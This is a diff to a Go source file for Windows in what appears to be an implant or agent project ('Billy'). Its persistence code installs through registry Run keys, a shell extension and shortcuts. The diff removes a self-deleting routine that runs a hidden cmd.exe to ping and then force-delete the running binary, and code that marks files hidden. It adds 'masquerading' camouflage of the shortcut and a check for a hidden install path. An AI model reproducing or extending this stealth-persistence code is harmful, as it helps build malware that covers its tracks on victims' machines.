@@ -1,9 +1,10 @@
 //go:build windows
-// +build windows
 
 package persistence
 
 import (
+	"Billy/agent/internal/MITRE/masquerading"
+	"Billy/agent/internal/pathutil"
 	"Billy/domain/constants"
 	"Billy/domain/errs"
 	"fmt"
@@ -11,7 +12,6 @@ import (
 	"os/exec"
 	"path/filepath"
 	"strings"
-	"unsafe"
 
 	"golang.org/x/sys/windows"
 	"golang.org/x/sys/windows/registry"
@@ -24,8 +24,11 @@ func newPersistence() Persistence {
 }
 
 func (p *WindowsPersistence) CheckExists() bool {
-	currentPath, _ := os.Executable()
-	return strings.Contains(currentPath, constants.PersistenceDir_Windows)
+	currentPath, err := os.Executable()
+	if err != nil {
+		return false
+	}
+	return pathutil.SamePath(currentPath, constants.HiddenPath_Windows)
 }
 
 func (p *WindowsPersistence) Setup() error {
@@ -38,8 +41,6 @@ func (p *WindowsPersistence) Setup() error {
 		p.setupShellExtension,
 	}
 
-	defer p.deletBin()
-
 	for _, method := range methods {
 		if method() {
 			return nil
@@ -47,23 +48,6 @@ func (p *WindowsPersistence) Setup() error {
 	}
 
 	return errs.ErrMITREPersistenceAllMethodsFailed
-}
-
-func (p *WindowsPersistence) deletBin() error {
-	exePath, err := os.Executable()
-	if err != nil {
-		return err
-	}
-
-	delCmd := fmt.Sprintf("ping 127.0.0.1 -n 3 > nul & del /F /Q \"%s\"",
-		exePath)
-
-	cmd := exec.Command("cmd.exe", "/C", delCmd)
-	cmd.SysProcAttr = &windows.SysProcAttr{
-		HideWindow:    true,
-		CreationFlags: windows.CREATE_NEW_PROCESS_GROUP,
-	}
-	return cmd.Start()
 }
 
 func (p *WindowsPersistence) setupRegistryRun() bool {
@@ -171,7 +155,7 @@ lnk.Save
 		return false
 	}
 
-	p.setHiddenAttribute(lnkPath)
+	_ = masquerading.Camouflage(lnkPath)
 
 	return true
 }
@@ -270,12 +254,4 @@ func (p *WindowsPersistence) verifyRegistryValue(keyPath, valueName, expectedVal
 	}
 
 	return strings.Contains(value, constants.PersistenceName_Windows)
-}
-
-func (p *WindowsPersistence) setHiddenAttribute(path string) {
-	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procSetFileAttributes := kernel32.NewProc("SetFileAttributesW")
-
-	ptr, _ := windows.UTF16PtrFromString(path)
-	procSetFileAttributes.Call(uintptr(unsafe.Pointer(ptr)), uintptr(0x2))
 }
